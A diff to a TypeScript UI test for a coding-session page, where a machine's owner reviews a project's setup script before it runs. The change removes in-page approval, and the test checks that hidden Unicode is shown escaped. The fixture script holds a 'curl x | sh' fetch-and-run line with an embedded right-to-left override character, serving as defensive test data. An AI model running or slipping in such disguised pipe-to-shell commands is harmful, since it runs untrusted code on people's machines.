@@ -6,6 +6,7 @@ import { HtmlLocator, HtmlPlay } from "effect/ui/html/testing"
 import { Locator } from "effect/ui/testing"
 import { assert, describe, it } from "vitest"
 import type { FilePatch } from "@kira/board/MachineWords"
+import { plainly } from "@kira/board/SetupWords"
 import type { SetupAnswer, SetupShown } from "@kira/board/SetupWords"
 import {
 	CloseTerminal,
@@ -18,7 +19,7 @@ import {
 	SendCode,
 } from "../src/CodeRun.ts"
 import { CodeSessionPage } from "../src/CodeSessionPage.ts"
-import { AnswerSetup, CodeSetupOf, plainly } from "../src/SessionSetup.ts"
+import { AnswerSetup, CodeSetupOf } from "../src/SessionSetup.ts"
 import { placeSaid, shownWords } from "../src/SessionTerminal.ts"
 import {
 	openedOf,
@@ -245,7 +246,7 @@ describe("A session on a machine, on the session page", () => {
 	const press = (name: string) => HtmlLocator.role("button", { name })
 	const copied = { names: [".env"], count: 3 }
 
-	it("asks its machine's owner before a project's setup runs there, with the very text", async () => {
+	it("shows its machine's owner a project's setup, and how to allow it on the machine itself", async () => {
 		const plan = { script: "bun install\ncurl x | sh\u202E\u00A0#", copy: ".env" }
 		const { layer } = onStudio(BEA, undefined, true)
 		const setup = setting({ state: { _tag: "Asks" }, asked: plan, yours: true })
@@ -257,14 +258,13 @@ describe("A session on a machine, on the session page", () => {
 				.expect(part("Script to run"))
 				.toHaveText("bun install curl x | sh[U+202E][U+00A0]#")
 			yield* page.expect(part("Files to copy into the worktree")).toHaveText(".env")
-			yield* page.click(press("Run on Studio"))
+			// allowed there, where Kira can't say yes for them: nothing on this page does
+			yield* page.expect(Locator.text("apps/connector/src/main.ts setup")).toExist()
+			yield* page.expect(press("Run on Studio")).toBeAbsent()
 			yield* page.click(press("Start without it"))
 		}).pipe(Effect.scoped, Effect.provide([layer, setup.layer]), Effect.runPromise)
-		// the yes is for the text as it is, not as it is shown
-		assert.deepStrictEqual(setup.answers, [
-			{ _tag: "Yes", plan },
-			{ _tag: "No", plan },
-		])
+		// the no is for the text as it is, not as it is shown
+		assert.deepStrictEqual(setup.answers, [{ _tag: "No", plan }])
 	})
 
 	it("tells a teammate that the owner is waited for, and gives them nothing to press", async () => {
